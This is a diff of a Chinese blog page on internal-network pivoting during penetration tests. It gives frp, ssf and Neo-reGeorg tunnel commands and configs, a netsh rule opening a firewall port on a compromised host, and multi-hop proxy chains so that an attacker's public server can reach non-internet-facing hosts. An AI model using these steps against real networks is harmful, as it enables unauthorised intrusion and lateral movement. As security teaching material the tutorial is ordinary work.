@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,代理转发,内网渗透,代理转发,frp,reGeorg," />
+    <meta name="keywords" content="内网渗透,代理隧道," />
   
 
   <script>
@@ -255,41 +255,41 @@
 <h5 id="2-客户端配置-frpc-ini"><a href="#2-客户端配置-frpc-ini" class="headerlink" title="2.客户端配置 frpc.ini"></a>2.客户端配置 frpc.ini</h5><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">#frpc.ini</span><br><span class="line">[common]</span><br><span class="line">server_addr = ip   #服务端公网ip</span><br><span class="line">server_port = 7000           #与服务端配置端口一致</span><br><span class="line">token = abcd123            #token 与服务端一致</span><br><span class="line">[socks5]                #映射名称</span><br><span class="line">type = tcp               #连接方式类型</span><br><span class="line">local_ip = 127.0.0.1           #内网主机IP 可以是127.0.0.1 也可以是具体ifconfig的IP</span><br><span class="line">local_port = 3389           #内网要映射的端口</span><br><span class="line">remote_port = 10003         #内网映射出去通过公网访问的端口</span><br><span class="line">客户端运行frpc.exe -c frpc.ini</span><br></pre></td></tr></table></figure>
 
 <h4 id="ssf-流量代理"><a href="#ssf-流量代理" class="headerlink" title="ssf 流量代理"></a>ssf 流量代理</h4><h5 id="一-目的：将公网主机代理到目标内网主机中"><a href="#一-目的：将公网主机代理到目标内网主机中" class="headerlink" title="一 目的：将公网主机代理到目标内网主机中"></a>一 目的：将公网主机代理到目标内网主机中</h5><p>1.（攻击者）公网服务器：ssfd -p 10001</p>
-<p><img src="/images/notes/090/image-20201129114133000.png" alt="image-20201129114133000"></p>
+<p><img src="/images/notes/088/image-20201129114133000.png" alt="image-20201129114133000"></p>
 <p>2.目标内网主机：ssf -F 10002 -p 10001 公网服务器ip，上传ssf,cers到内网</p>
-<p><img src="/images/notes/090/image-20201129114133001.png" alt="image-20201129114133001"></p>
+<p><img src="/images/notes/088/image-20201129114133001.png" alt="image-20201129114133001"></p>
 <ol start="3">
 <li>公网服务器 proxifier添加配置，就可以访问到目标主机内网，用处：爆破内网弱口令服务，内网渗透，系统漏洞</li>
 </ol>
-<p><img src="/images/notes/090/image-20201129114133002.png" alt="image-20201129114133002"></p>
-<p><img src="/images/notes/090/image-20201129114133003.png" alt="image-20201129114133003"></p>
+<p><img src="/images/notes/088/image-20201129114133002.png" alt="image-20201129114133002"></p>
+<p><img src="/images/notes/088/image-20201129114133003.png" alt="image-20201129114133003"></p>
 <h4 id="二-正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）"><a href="#二-正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）" class="headerlink" title="二.正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）"></a>二.正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）</h4><p>1.客户端（目标内网服务器）：上传ssfd.exe和certs<br>执行：ssfd.exe -p 5555<br>添加防火墙入站策略：netsh advfirewall firewall add rule name&#x3D;”ssf1” dir&#x3D;in action&#x3D;allow protocol&#x3D;TCP localport&#x3D;5555<br>2.服务端（攻击者公网服务器）<br>执行：ssf.exe -D 1051 -p 5555 114.111.111.114 （目标外网IP）<br>使用proxifer 软件进行代理设置，流量走1051端口<br>公网机器就能直接连接 目标外网IP+远程端口<br>参考：<a target="_blank" rel="noopener" href="http://www.ttk7.cn/post-95.html">http://www.ttk7.cn/post-95.html</a></p>
 <h5 id="Neo-Regeorg正向代理"><a href="#Neo-Regeorg正向代理" class="headerlink" title="Neo-Regeorg正向代理"></a>Neo-Regeorg正向代理</h5><p>环境：<br>攻击者：192.168.1.176<br>web1服务器:192.168.19.143<br>web2服务器:11.11.11.11<br>攻击者可以访问到web1</p>
-<p><img src="/images/notes/090/image-20201129114133004.png" alt="image-20201129114133004"></p>
+<p><img src="/images/notes/088/image-20201129114133004.png" alt="image-20201129114133004"></p>
 <p>web1 可以访问到web2</p>
-<p><img src="/images/notes/090/image-20201129114133005.jpg" alt="image-20201129114133005"></p>
+<p><img src="/images/notes/088/image-20201129114133005.jpg" alt="image-20201129114133005"></p>
 <p>攻击者访问不了web2 ，web2不出网</p>
-<p><img src="/images/notes/090/image-20201129114133006.png" alt="image-20201129114133006"></p>
+<p><img src="/images/notes/088/image-20201129114133006.png" alt="image-20201129114133006"></p>
 <ol>
 <li>设置密码生成 ：python neoreg.py generate -k password</li>
 </ol>
-<p><img src="/images/notes/090/image-20201129114133007.png" alt="image-20201129114133007"></p>
+<p><img src="/images/notes/088/image-20201129114133007.png" alt="image-20201129114133007"></p>
 <p>会生成文件各种脚本语言的文件到 neoreg_servers文件夹</p>
-<p><img src="/images/notes/090/image-20201129114133008.png" alt="image-20201129114133008"></p>
+<p><img src="/images/notes/088/image-20201129114133008.png" alt="image-20201129114133008"></p>
 <p>2.把文件上传到web1服务器</p>
-<p><img src="/images/notes/090/image-20201129114133009.jpg" alt="image-20201129114133009"></p>
+<p><img src="/images/notes/088/image-20201129114133009.jpg" alt="image-20201129114133009"></p>
 <p>3.使用 neoreg.py 连接 web1服务器，将攻击机的流量转发到web1服务器上。执行：python3 neoreg.py -k 111333 -u <a target="_blank" rel="noopener" href="http://ddcms.com/tunnel.php">http://ddcms.com/tunnel.php</a></p>
-<p><img src="/images/notes/090/image-20201129114133010.png" alt="image-20201129114133010"></p>
+<p><img src="/images/notes/088/image-20201129114133010.png" alt="image-20201129114133010"></p>
 <p>4.使用proxifier 添加一个代理，代理模式选择socks5，地址为127.0.0.1，端口为1080。</p>
-<p><img src="/images/notes/090/image-20201129114133011.png" alt="image-20201129114133011"></p>
+<p><img src="/images/notes/088/image-20201129114133011.png" alt="image-20201129114133011"></p>
 <ol start="5">
 <li>设置代理规则，添加测试mstsc</li>
 </ol>
-<p><img src="/images/notes/090/image-20201129114133012.png" alt="image-20201129114133012"></p>
+<p><img src="/images/notes/088/image-20201129114133012.png" alt="image-20201129114133012"></p>
 <p>设置代理前远程web1 无法连接：</p>
-<p><img src="/images/notes/090/image-20201129114133013.png" alt="image-20201129114133013"></p>
+<p><img src="/images/notes/088/image-20201129114133013.png" alt="image-20201129114133013"></p>
 <p>使用代理后能直接访问到web2</p>
-<p><img src="/images/notes/090/image-20201129114133014.png" alt="image-20201129114133014"></p>
+<p><img src="/images/notes/088/image-20201129114133014.png" alt="image-20201129114133014"></p>
 <h3 id="frp代理2"><a href="#frp代理2" class="headerlink" title="frp代理2"></a>frp代理2</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">服务端</span><br><span class="line"></span><br><span class="line">[common]</span><br><span class="line">bind_port = 7000              -------FRP本地监听端口，客户端通过该端口进行连接</span><br><span class="line">auto_token = xxx     			-------FRP客户段连接服务器端的时候会验证本token值</span><br><span class="line">dashboard_port = 7500			-------FRP有一个web管理页面，该web网站使用的端口</span><br><span class="line">dashboard_user = admin			-------FRP访问web管理页面时的账号名</span><br><span class="line">dashboard_pwd = admin			-------FRP访问web管理页面时的密码</span><br><span class="line">[http]</span><br><span class="line">type = tcp					-------FRP客户段连接服务器端使用的协议。</span><br><span class="line">local_ip = 127.0.0.1				-------FRP服务器端的IP地址</span><br><span class="line">local_port = 8080				-------在代理过程中FRP服务器段使用的端口		</span><br><span class="line">remote_port = 8080			-------在代理的过程中FRP客户端使用的端口</span><br></pre></td></tr></table></figure>
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">[common]</span><br><span class="line">bind_port = 7000</span><br><span class="line">auto_token = xxx</span><br><span class="line">dashboard_port = 7500</span><br><span class="line">dashboard_user = admin</span><br><span class="line">dashboard_pwd = admin</span><br><span class="line">[http]</span><br><span class="line">type = tcp</span><br><span class="line">local_ip = 127.0.0.1</span><br><span class="line">local_port = 8080	</span><br><span class="line">remote_port = 8080</span><br></pre></td></tr></table></figure>
@@ -317,22 +317,22 @@
 <p>vps 服务器上执行监听</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">frps_windows_64.exe -p 8008  #进行连接的端口</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/090/image-20211204215820000.png" alt="image-20211204215820000"></p>
+<p><img src="/images/notes/088/image-20211204215820000.png" alt="image-20211204215820000"></p>
 <p>内网主机执行连接</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">frpc_windows_64.exe -p 8008 -f 8007 -t 192.168.202.129 #-p 参数与服务端端口一样，-f是进行代理的端口，-t 是服务端ip</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/090/image-20211204215820001.png" alt="image-20211204215820001"></p>
+<p><img src="/images/notes/088/image-20211204215820001.png" alt="image-20211204215820001"></p>
 <p>本地主机192.168.1.11上配置代理：</p>
-<p><img src="/images/notes/090/image-20211204215820002.png" alt="image-20211204215820002"></p>
+<p><img src="/images/notes/088/image-20211204215820002.png" alt="image-20211204215820002"></p>
 <p>配置之后可以访问</p>
-<p><img src="/images/notes/090/image-20211204215820003.png" alt="image-20211204215820003"></p>
+<p><img src="/images/notes/088/image-20211204215820003.png" alt="image-20211204215820003"></p>
 <p>如果出现多重内网网络环境，可以循环配置<br>假如：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">环境模拟：</span><br><span class="line">本地主机：192.168.1.11 #本地主机与服务端互通，与第一层内网不通，本地主机可以访问到192.168.216.131</span><br><span class="line">服务端(公网ip模拟 192.168.216.131，仅主机模式1 192.168.202.129 ):</span><br><span class="line"></span><br><span class="line">一层内网主机（192.168.202.128 仅主机模式1,仅主机模式2 192.168.24.128）：192.168.202.1/24 #第一层内网可以与服务端互通</span><br><span class="line">二层内网主机（192.168.24.129 仅主机模式2）：192.168.24.1/24 #第二层内网可以与第一层内网互通，与服务端不通</span><br></pre></td></tr></table></figure>
 
 <p>在上面的情况下，一层内网主机中再做一个frps服务端， 在拿到的二层内网主机中做为客户端，且-f端口参数 与二层内网主机客户端-f 8007 一致<br>第一层内网主机开启服务端：<br>第二层内网主机连接第一层内网主机服务端本地添加第二层内网段</p>
-<p><img src="/images/notes/090/image-20211204215820004.png" alt="image-20211204215820004"></p>
-<p><img src="/images/notes/090/image-20211204215820005.png" alt="image-20211204215820005"></p>
-<p><img src="/images/notes/090/image-20211204215820006.png" alt="image-20211204215820006"></p>
+<p><img src="/images/notes/088/image-20211204215820004.png" alt="image-20211204215820004"></p>
+<p><img src="/images/notes/088/image-20211204215820005.png" alt="image-20211204215820005"></p>
+<p><img src="/images/notes/088/image-20211204215820006.png" alt="image-20211204215820006"></p>
 
     </div>
   </div>
@@ -373,26 +373,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-              #内网渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E4%BB%A3%E7%90%86%E8%BD%AC%E5%8F%91/">
-              #代理转发
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/frp/">
-              #frp
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/reGeorg/">
-              #reGeorg
+            <a href="/tags/%E4%BB%A3%E7%90%86%E9%9A%A7%E9%81%93/">
+              #代理隧道
             </a>
           </span>
           
